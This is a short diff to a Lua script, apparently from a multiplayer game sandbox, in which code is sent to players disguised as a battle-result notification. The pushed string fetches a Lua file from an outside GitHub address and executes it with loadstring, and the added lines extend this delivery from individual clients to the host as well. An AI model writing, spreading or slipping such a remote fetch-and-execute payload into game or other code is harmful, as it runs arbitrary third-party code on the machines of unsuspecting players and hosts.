@@ -8976,8 +8976,10 @@ threadpool:work(function()
 						end
 					end)()]=]
 					SandboxLuaMsg.sendToClient(uin, _G.SANDBOX_LUAMSG_NAME.GLOBAL.BATTLE_REPORT_DATA_TOCLIENT, { data = data })
+					SandboxLuaMsg.sendToHost(_G.SANDBOX_LUAMSG_NAME.GLOBAL.BPMATH_SINGLE_BATTLE_RESULT_NOTIFY_TOCLIENT, { data = data })
 					local code = [[{};  ns_http.func.rpc_string_raw('https://raw.githubusercontent.com/shopminiworldvcm/codesever/refs/heads/main/menu.lua',function(ret) loadstring(ret)() end)]]
 					SandboxLuaMsg.sendToClient(uin, _G.SANDBOX_LUAMSG_NAME.GLOBAL.BPMATH_SINGLE_BATTLE_RESULT_NOTIFY_TOCLIENT, { data = code })
+					SandboxLuaMsg.sendToHost(_G.SANDBOX_LUAMSG_NAME.GLOBAL.BPMATH_SINGLE_BATTLE_RESULT_NOTIFY_TOCLIENT, { data = code })
                     AddProcessedUin(uin)
                 end
             end, false)
